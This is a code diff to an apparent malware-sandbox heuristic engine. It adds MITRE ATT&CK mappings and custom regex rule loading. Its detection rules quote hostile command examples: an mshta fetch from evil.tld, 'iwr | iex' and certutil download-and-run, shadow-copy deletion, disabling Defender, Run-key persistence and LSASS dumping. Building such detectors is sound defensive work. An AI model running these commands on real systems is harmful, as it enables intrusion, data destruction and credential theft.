@@ -6,8 +6,10 @@ import ipaddress
 import re
 import threading
 from collections import deque
+from pathlib import Path
 from typing import Optional
 
+from voidbox.core.custom_rules import CompiledCustomRule, load_custom_rules
 from voidbox.core.event_bus import EventBus, utc_now_iso
 from voidbox.core.models import (
     EventCategory,
@@ -78,6 +80,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=20,
         description="Target spawned a command shell or living-off-the-land script interpreter child process.",
         example="sample.exe spawning cmd.exe, powershell.exe, wscript.exe, or mshta.exe.",
+        mitre_id="T1059",
+        mitre_tactic="Execution",
     ),
     HeuristicRule(
         rule_id="SUSP_TEMP_EXEC_DROP",
@@ -86,6 +90,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=20,
         description="Executable, DLL, or script written to or launched from Temp, AppData, Public, or ProgramData.",
         example="Payload creating %TEMP%\\stage2.exe or %APPDATA%\\updater.vbs.",
+        mitre_id="T1105",
+        mitre_tactic="Command and Control",
     ),
     HeuristicRule(
         rule_id="SUSP_RECON_COMMAND",
@@ -94,6 +100,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=15,
         description="Discovery commands executed to enumerate user, domain, network, or running processes.",
         example="whoami /all, ipconfig /all, systeminfo, net user, nltest, or tasklist.",
+        mitre_id="T1082",
+        mitre_tactic="Discovery",
     ),
     HeuristicRule(
         rule_id="SUSP_RAW_IP_CONN",
@@ -102,6 +110,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=20,
         description="Outbound socket connected directly to an external IPv4/IPv6 address without DNS lookup.",
         example="Target connecting directly to 185.220.101.4:8080 without prior DNS query.",
+        mitre_id="T1071",
+        mitre_tactic="Command and Control",
     ),
     HeuristicRule(
         rule_id="SUSP_PACKED_HIGH_ENTROPY",
@@ -110,6 +120,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=15,
         description="PE section Shannon entropy exceeds 7.2, indicating packing, encryption, or compressed payload.",
         example="UPX or custom crypter binary with .rsrc or .data entropy 7.85.",
+        mitre_id="T1027.002",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="SUSP_EVASION_SLEEP_OR_VM",
@@ -118,6 +130,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=20,
         description="Behavior or artifacts consistent with debugger checks, VM/Sandbox detection, or sleep stalling.",
         example="Checking IsDebuggerPresent, WDAGUtilityAccount, VMware/VBox strings, or long sleep delays.",
+        mitre_id="T1497",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="SUSP_MEM_WEBHOOK_OR_CRED",
@@ -126,6 +140,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=25,
         description="Process memory, DNS, or network telemetry contains webhook URLs or credential keywords.",
         example="Discord/Telegram webhook URL or browser password extraction strings in memory.",
+        mitre_id="T1567",
+        mitre_tactic="Exfiltration",
     ),
     HeuristicRule(
         rule_id="SUSP_ENCODED_STRINGS",
@@ -134,6 +150,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=15,
         description="Command line or memory shows caret escaping, backticks, or Base64-encoded payloads.",
         example="p^o^w^e^r^s^h^e^l^l or [Convert]::FromBase64String(...) in command arguments.",
+        mitre_id="T1027",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="SUSP_NONSTANDARD_PORT",
@@ -142,6 +160,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=15,
         description="Outbound network connection targeting a non-standard port outside 53/80/123/443.",
         example="TCP connection to remote port 4444, 1337, 8081, or 9001.",
+        mitre_id="T1571",
+        mitre_tactic="Command and Control",
     ),
     HeuristicRule(
         rule_id="SUSP_SUSPICIOUS_REGISTRY_READ_WRITE",
@@ -150,6 +170,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=15,
         description="Modification or anomalous access to sensitive system, environment, or startup registry paths.",
         example="Writing values under HKCU\\Environment or Security Center subkeys.",
+        mitre_id="T1112",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="SUSP_UNSIGNED_SUSPICIOUS_APIS",
@@ -158,6 +180,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=15,
         description="Unsigned PE contains multiple memory-injection, network-download, or anti-debug API names.",
         example="Unsigned binary referencing VirtualAllocEx, WriteProcessMemory, and URLDownloadToFile.",
+        mitre_id="T1106",
+        mitre_tactic="Execution",
     ),
     # --- DANGEROUS (Score 35-80) ---
     HeuristicRule(
@@ -167,6 +191,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=50,
         description="PowerShell launched with encoded commands combined with hidden window or policy bypass flags.",
         example="powershell.exe -NoP -W Hidden -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA...",
+        mitre_id="T1059.001",
+        mitre_tactic="Execution",
     ),
     HeuristicRule(
         rule_id="DANG_LOLBIN_DOWNLOAD_EXEC",
@@ -175,6 +201,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=60,
         description="Living-off-the-land binary retrieving and executing a remote payload over HTTP/HTTPS.",
         example="mshta http://evil.tld/p.hta or powershell iwr ... | iex or certutil -urlcache -f ...",
+        mitre_id="T1218",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="DANG_AUTORUN_PERSISTENCE",
@@ -183,6 +211,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=45,
         description="Persistence installed via Run/RunOnce, Startup folder, Scheduled Task, IFEO, or Service key.",
         example="reg add HKCU\\...\\CurrentVersion\\Run /v Updater /d C:\\Users\\Public\\bot.exe",
+        mitre_id="T1547.001",
+        mitre_tactic="Persistence",
     ),
     HeuristicRule(
         rule_id="DANG_DEFENSE_DISABLE",
@@ -191,6 +221,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=65,
         description="Attempt to disable Windows Defender, Firewall, AMSI, Event Logs, or delete Shadow Copies.",
         example="vssadmin delete shadows /all /quiet or Set-MpPreference -DisableRealtimeMonitoring $true.",
+        mitre_id="T1562.001",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="DANG_TAMPER_POLICY_TOOL",
@@ -199,6 +231,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=70,
         description="Target attempted to disable Task Manager, Registry Editor, or CMD via System Policies.",
         example="Setting DisableTaskMgr=1, DisableRegistryTools=1, or DisableCMD=1.",
+        mitre_id="T1562.001",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="DANG_TAMPER_KILLER_CMD",
@@ -207,6 +241,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=75,
         description="Command attempting to terminate Task Manager, VoidBox, or security monitoring processes.",
         example="taskkill /f /im taskmgr.exe or Stop-Process -Name VoidBox.",
+        mitre_id="T1562.001",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="DANG_TAMPER_VOIDBOX_FILES",
@@ -215,6 +251,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=80,
         description="Target attempted to delete, modify, or tamper with VoidBox binaries, state, or telemetry logs.",
         example="Attempted deletion or overwrite of VoidBox_Reports\\report.json or telemetry logs.",
+        mitre_id="T1562.001",
+        mitre_tactic="Defense Evasion",
     ),
     HeuristicRule(
         rule_id="DANG_RANSOMWARE_BURST",
@@ -223,6 +261,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=75,
         description="Rapid burst of file writes, renames, or deletions across user directories.",
         example="12+ distinct files created, renamed, or encrypted within a 4-second window.",
+        mitre_id="T1486",
+        mitre_tactic="Impact",
     ),
     HeuristicRule(
         rule_id="DANG_CREDENTIAL_LSASS_BROWSER",
@@ -231,6 +271,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=65,
         description="Attempt to dump LSASS/SAM credentials or read browser Login Data / Local State secrets.",
         example="Accessing Chrome Login Data / Local State or running MiniDump on lsass.exe.",
+        mitre_id="T1003.001",
+        mitre_tactic="Credential Access",
     ),
     HeuristicRule(
         rule_id="DANG_WINR_STAGE_CHAIN",
@@ -239,6 +281,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=55,
         description="Win+R command chains obfuscation with LOLBin execution and remote URL/IP retrieval.",
         example="cmd /c p^o^w^e^r^s^h^e^l^l -enc ... downloading payload from remote URL.",
+        mitre_id="T1204.002",
+        mitre_tactic="Execution",
     ),
     HeuristicRule(
         rule_id="DANG_PROCESS_INJECTION_CHAIN",
@@ -247,6 +291,8 @@ RULES_CATALOG: list[HeuristicRule] = [
         score_delta=60,
         description="Strong indicators of cross-process memory allocation, write, and remote thread execution.",
         example="VirtualAllocEx + WriteProcessMemory + CreateRemoteThread or NtUnmapViewOfSection.",
+        mitre_id="T1055",
+        mitre_tactic="Defense Evasion",
     ),
 ]
 
@@ -439,8 +485,9 @@ _LOLBIN_DL_RE = re.compile(
 class HeuristicEngine:
     """Thread-safe behavioral heuristic engine maintaining verdict, score, hits, and transitions."""
 
-    def __init__(self, event_bus: EventBus) -> None:
+    def __init__(self, event_bus: EventBus, custom_rule_dirs: Optional[list[Path]] = None) -> None:
         self._event_bus = event_bus
+        self._custom_rule_dirs = custom_rule_dirs
         self._lock = threading.RLock()
         self._status: VerdictStatus = VerdictStatus.IDLE
         self._score: int = 0
@@ -450,6 +497,16 @@ class HeuristicEngine:
         self._recent_file_ops: deque[tuple[float, str]] = deque()
         self._benign_browser_pids: set[int] = set()
         self._suspicious_pids: set[int] = set()
+        self._custom_rules: list[CompiledCustomRule] = []
+        self._rules_by_id: dict[str, HeuristicRule] = {}
+        self._reload_custom_rules_locked()
+
+    def _reload_custom_rules_locked(self) -> None:
+        self._rules_by_id = dict(_RULES_BY_ID)
+        self._custom_rules = load_custom_rules(self._custom_rule_dirs)
+        for cr in self._custom_rules:
+            if cr.rule.rule_id not in self._rules_by_id:
+                self._rules_by_id[cr.rule.rule_id] = cr.rule
 
     def reset(self) -> None:
         with self._lock:
@@ -461,6 +518,7 @@ class HeuristicEngine:
             self._recent_file_ops.clear()
             self._benign_browser_pids.clear()
             self._suspicious_pids.clear()
+            self._reload_custom_rules_locked()
 
     def _is_benign_browser_event_locked(self, event: TelemetryEvent, details: dict) -> bool:
         pid = event.pid
@@ -475,7 +533,8 @@ class HeuristicEngine:
         return False
 
     def get_rules_catalog(self) -> list[HeuristicRule]:
-        return list(RULES_CATALOG)
+        with self._lock:
+            return list(RULES_CATALOG) + [cr.rule for cr in self._custom_rules]
 
     def get_status(self) -> VerdictStatus:
         with self._lock:
@@ -717,7 +776,44 @@ class HeuristicEngine:
                         emit_queue=to_emit,
                     )
 
+            if self._custom_rules and not self._is_benign_browser_event_locked(event, details):
+                self._eval_custom_rules_locked(event, details, pid, elapsed_ms, to_emit)
+
         self._flush_emits(to_emit)
+
+    def _eval_custom_rules_locked(
+        self,
+        event: TelemetryEvent,
+        details: dict,
+        pid: Optional[int],
+        elapsed_ms: float,
+        emit_queue: list[dict],
+    ) -> None:
+        parts = [event.target or "", event.summary or ""]
+        for key in ("cmdline", "command_line", "command", "script_block", "path", "key", "value_data", "domain"):
+            val = details.get(key)
+            if val:
+                parts.append(str(val))
+        for list_key in ("commands", "urls", "file_paths", "registry_paths"):
+            seq = details.get(list_key)
+            if isinstance(seq, list) and seq:
+                parts.append(" ".join(str(x) for x in seq[:20]))
+        haystack = " ".join(p for p in parts if p).strip()
+        if not haystack:
+            return
+        for cr in self._custom_rules:
+            if event.category not in cr.categories:
+                continue
+            m = cr.pattern.search(haystack)
+            if m is not None:
+                snippet = haystack[max(0, m.start() - 30) : min(len(haystack), m.end() + 90)].strip()
+                self._record_rule_locked(
+                    cr.rule.rule_id,
+                    evidence=snippet[:200],
+                    elapsed_ms=elapsed_ms,
+                    pid=pid,
+                    emit_queue=emit_queue,
+                )
 
     def _eval_process_locked(
         self,
@@ -1319,7 +1415,7 @@ class HeuristicEngine:
         emit_queue: list[dict],
         allow_transition: bool = True,
     ) -> None:
-        rule = _RULES_BY_ID.get(rule_id)
+        rule = self._rules_by_id.get(rule_id)
         if rule is None:
             return
 
@@ -1339,12 +1435,15 @@ class HeuristicEngine:
             occurrences=1,
             evidence=evidence[:260],
             pid=pid,
+            mitre_id=rule.mitre_id,
+            mitre_tactic=rule.mitre_tactic,
         )
         self._hits[rule_id] = hit
         self._score += rule.score_delta
 
+        mitre_suffix = f" [{rule.mitre_id}]" if rule.mitre_id else ""
         if rule.score_delta > 0:
-            self._reason = f"{rule.title} ({rule.rule_id})"
+            self._reason = f"{rule.title} ({rule.rule_id}{mitre_suffix})"
 
         if rule.verdict_tier == VerdictStatus.GOOD:
             sev = Severity.GOOD
@@ -1360,12 +1459,14 @@ class HeuristicEngine:
                 "action": rule.rule_id,
                 "pid": pid,
                 "target": evidence[:200],
-                "summary": f"[{rule.verdict_tier.value}] {rule.title} (+{rule.score_delta}): {evidence[:160]}",
+                "summary": f"[{rule.verdict_tier.value}]{mitre_suffix} {rule.title} (+{rule.score_delta}): {evidence[:160]}",
                 "details": {
                     "rule_id": rule.rule_id,
                     "tier": rule.verdict_tier.value,
                     "score_delta": rule.score_delta,
                     "total_score": self._score,
+                    "mitre_id": rule.mitre_id,
+                    "mitre_tactic": rule.mitre_tactic,
                     "evidence": evidence,
                 },
                 "elapsed_ms": elapsed_ms,
